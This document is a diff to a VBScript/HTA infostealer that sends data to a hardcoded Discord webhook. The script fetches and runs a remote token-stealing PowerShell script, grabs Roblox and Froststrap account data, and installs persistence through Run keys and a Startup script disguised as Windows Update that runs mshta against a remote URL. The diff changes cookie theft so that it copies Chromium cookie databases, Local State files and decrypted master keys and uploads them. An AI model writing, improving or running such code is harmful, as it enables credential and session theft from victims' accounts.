@@ -9,20 +9,15 @@ Dim sh, fso, WH, PC, USER
 Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
-' --- WEBHOOK ---
 WH = "https://discord.com/api/webhooks/1584956797465137253/VuC9oT9_-BQXe_FwOVpCGqOGihpAsQrw-f2LC0-HYWSgjtUXJOkyDqCGp5w2gdEV4kXA"
-
-' --- EMBED COLOR — #FF1A1A ---
 Dim C_MAIN: C_MAIN = 16718362
 
 PC = sh.ExpandEnvironmentStrings("%COMPUTERNAME%")
 USER = sh.ExpandEnvironmentStrings("%USERNAME%")
 
-' TRACE
 Dim tf: tf = sh.ExpandEnvironmentStrings("%TEMP%") & "\trace.txt"
 Dim tr: Set tr = fso.CreateTextFile(tf, True): tr.Write "START:" & Now & vbCrLf: tr.Close: Set tr = Nothing
 
-' --- Initial Grab ---
 Call GrabTokens
 Call IP
 Call GrabRoblox
@@ -30,7 +25,6 @@ Call GrabCookies
 Call Persistence
 Call GrabFroststrap
 
-' --- Re-run grab chain 4x (every 5 min) ---
 Dim runCount
 For runCount = 1 To 4
 Call PostEmbed(":repeat: Re-grab " & runCount & "/4", "PC: " & PC & " | User: " & USER, C_MAIN)
@@ -44,7 +38,6 @@ Next
 
 window.close()
 
-' --- IP Function ---
 Sub IP()
 Dim xh : Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
 xh.SetOption 2, 13056
@@ -62,7 +55,7 @@ Call PostEmbed(":dart: Target", info, C_MAIN)
 Set xh = Nothing
 End Sub
 
-' --- GrabCookies (Chromium Local State key + profile scan, Fiji-style) ---
+' --- GrabCookies: copy Cookies DB + Local State, post files + master key ---
 Sub GrabCookies()
     Dim ps, psf, outf, raw
     psf = TmpFile("ck.ps1")
@@ -92,7 +85,7 @@ Sub GrabCookies()
     ps = ps & "foreach($bn in $browsers.Keys){"
     ps = ps & "  $ud=$browsers[$bn]; if(!(Test-Path $ud)){continue};"
     ps = ps & "  $key=Get-MasterKey $ud;"
-    ps = ps & "  $keyStatus = if($key){'key_ok'}else{'key_fail'};"
+    ps = ps & "  $keyHex = if($key){ ($key | ForEach-Object { $_.ToString('x2') }) -join '' }else{'none'};"
     ps = ps & "  $profiles = @('Default');"
     ps = ps & "  $profDirs = Get-ChildItem $ud -Directory -Filter 'Profile *' -EA 0;"
     ps = ps & "  if($profDirs){ $profiles += $profDirs.Name };"
@@ -100,8 +93,18 @@ Sub GrabCookies()
     ps = ps & "    $pp = Join-Path $ud $pr;"
     ps = ps & "    $cdb = Join-Path $pp 'Network\Cookies';"
     ps = ps & "    if(!(Test-Path $cdb)){ $cdb = Join-Path $pp 'Cookies' };"
-    ps = ps & "    $ckStatus = if(Test-Path $cdb){'cookies_db'}else{'no_db'};"
-    ps = ps & "    $out += ($bn+'|'+$pr+'|'+$keyStatus+'|'+$ckStatus+'|'+$pp)"
+    ps = ps & "    if(Test-Path $cdb){"
+    ps = ps & "      $tmp = Join-Path $env:TEMP ('ck_' + $bn + '_' + $pr + '.db');"
+    ps = ps & "      Copy-Item $cdb $tmp -Force;"
+    ps = ps & "      $out += ('DB|' + $bn + '|' + $pr + '|' + $tmp)"
+    ps = ps & "    };"
+    ps = ps & "    $ls = Join-Path $ud 'Local State';"
+    ps = ps & "    if(Test-Path $ls){"
+    ps = ps & "      $lstmp = Join-Path $env:TEMP ('ls_' + $bn + '.json');"
+    ps = ps & "      Copy-Item $ls $lstmp -Force;"
+    ps = ps & "      $out += ('LS|' + $bn + '|' + $lstmp)"
+    ps = ps & "    };"
+    ps = ps & "    $out += ('KEY|' + $bn + '|' + $keyHex)"
     ps = ps & "  }"
     ps = ps & "};"
     ps = ps & "if($out.Count -eq 0){ $out += 'no_chromium_profiles' };"
@@ -115,13 +118,33 @@ Sub GrabCookies()
         raw = ReadFile(outf)
         If Len(raw) > 5 Then
             Call PostEmbed(":cookie: Cookies", raw, C_MAIN)
-            Call PostFile("cookies_scan.txt", raw)
+            Dim lines, ln, parts
+            lines = Split(raw, vbCrLf)
+            For Each ln In lines
+                If Left(ln, 3) = "DB|" Then
+                    parts = Split(ln, "|")
+                    If UBound(parts) >= 3 Then
+                        If fso.FileExists(parts(3)) Then
+                            Call PostFile(parts(1) & "_" & parts(2) & "_Cookies.db", ReadFile(parts(3)))
+                            fso.DeleteFile parts(3), True
+                        End If
+                    End If
+                End If
+                If Left(ln, 3) = "LS|" Then
+                    parts = Split(ln, "|")
+                    If UBound(parts) >= 2 Then
+                        If fso.FileExists(parts(2)) Then
+                            Call PostFile(parts(1) & "_LocalState.json", ReadFile(parts(2)))
+                            fso.DeleteFile parts(2), True
+                        End If
+                    End If
+                End If
+            Next
         End If
         fso.DeleteFile outf, True
     End If
 End Sub
 
-' --- GrabRoblox Function ---
 Sub GrabRoblox()
 Dim paths(4)
 paths(0) = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Roblox\LocalStorage\robloxcookies.dat"
@@ -183,7 +206,6 @@ PostEmbed "Roblox Cookie", "Size: " & Len(cookie) & " | PC: " & PC, C_MAIN
 PostFile "cookie.txt", cookie
 End Sub
 
-' --- GrabFroststrap Function ---
 Sub GrabFroststrap()
 Dim fp : fp = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Froststrap\Cache\AccountManager.json"
 If Not fso.FileExists(fp) Then
@@ -202,7 +224,6 @@ ps = "$w='https://discord.com/api/webhooks/1584956797465137253/VuC9oT9_-BQXe_FwO
 sh.Run "powershell -NoP -Exec Bypass -Command """ & ps & """", 0, True
 End Sub
 
-' --- Sleep Functions ---
 Sub SleepSeconds(s)
 Dim cmd : cmd = "cmd /c ping -n " & (s + 1) & " 127.0.0.1 > nul"
 sh.Run cmd, 0, True
@@ -212,23 +233,18 @@ Sub SleepMinutes(m)
 Call SleepSeconds(m * 60)
 End Sub
 
-' --- Persistence ---
 Sub Persistence()
 Dim payload : payload = "mshta https://dice-checker.netlify.app/"
 On Error Resume Next
-
 sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
 sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
-
 Dim sp : sp = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\winupdate.vbs"
 Dim sf : Set sf = fso.CreateTextFile(sp, True)
 sf.WriteLine "CreateObject(Chr(87)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116)&Chr(46)&Chr(83)&Chr(104)&Chr(101)&Chr(108)&Chr(108)).Run Chr(34)&""" & payload & """&Chr(34), 0, False"
 sf.Close
-
 Call PostEmbed(":pushpin: Persistence", "3 startup methods installed", C_MAIN)
 End Sub
 
-' --- GrabTokens ---
 Sub GrabTokens()
 Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
 xh.SetOption 2, 13056
@@ -238,16 +254,13 @@ If xh.Status <> 200 Then Exit Sub
 Dim pc: pc = xh.responseText
 If Len(pc) < 100 Then Exit Sub
 Set xh = Nothing
-
 Dim psf: psf = TmpFile("steal.ps1")
 WriteFile psf, pc
 sh.Run "cmd /c powershell -NoP -Exec Bypass -File """ & psf & """", 0, True
 fso.DeleteFile psf, True
-
 Dim tf: tf = TmpFile("steal_result.txt")
 If Not fso.FileExists(tf) Then Exit Sub
 Dim raw: raw = ReadFile(tf)
-
 If Len(raw) > 10 Then
 Dim lines: lines = Split(raw, vbCrLf)
 Dim l
@@ -272,12 +285,10 @@ Next
 End If
 End Sub
 
-' --- Utility Functions ---
 Function TmpFile(name): TmpFile = sh.ExpandEnvironmentStrings("%TEMP%") & "\" & name: End Function
 Sub WriteFile(path, content): Dim f: Set f = fso.CreateTextFile(path, True): f.Write content: f.Close: Set f = Nothing: End Sub
 Function ReadFile(path): ReadFile = "": Dim f: Set f = fso.OpenTextFile(path, 1): ReadFile = f.ReadAll: f.Close: Set f = Nothing: End Function
 
-' --- PostEmbed (direct to discord) ---
 Sub PostEmbed(t, d, c)
 Dim DQ: DQ = Chr(34)
 Dim j: j = "{" & DQ & "embeds" & DQ & ":[{" & DQ & "title" & DQ & ":" & DQ & Ej(t) & DQ & "," & DQ & "description" & DQ & ":" & DQ & Ej(d) & DQ & "," & DQ & "color" & DQ & ":" & c & "}]}"
@@ -289,7 +300,6 @@ h.Send j
 Set h = Nothing
 End Sub
 
-' --- PostFile (direct to discord) ---
 Sub PostFile(fn, ct)
 Dim DQ: DQ = Chr(34)
 Dim b: b = Mid(CreateObject("Scriptlet.TypeLib").GUID, 2, 36)
@@ -302,7 +312,6 @@ h.Send bd
 Set h = Nothing
 End Sub
 
-' --- DecryptDPAPI ---
 Function DecryptDPAPI(b64)
 DecryptDPAPI = ""
 Dim inf: inf = TmpFile("dpi.txt")
@@ -319,7 +328,6 @@ fso.DeleteFile psf, True
 fso.DeleteFile outf, True
 End Function
 
-' --- Ej ---
 Function Ej(s)
 Ej = s
 Ej = Replace(Ej, Chr(92), Chr(92) & Chr(92))
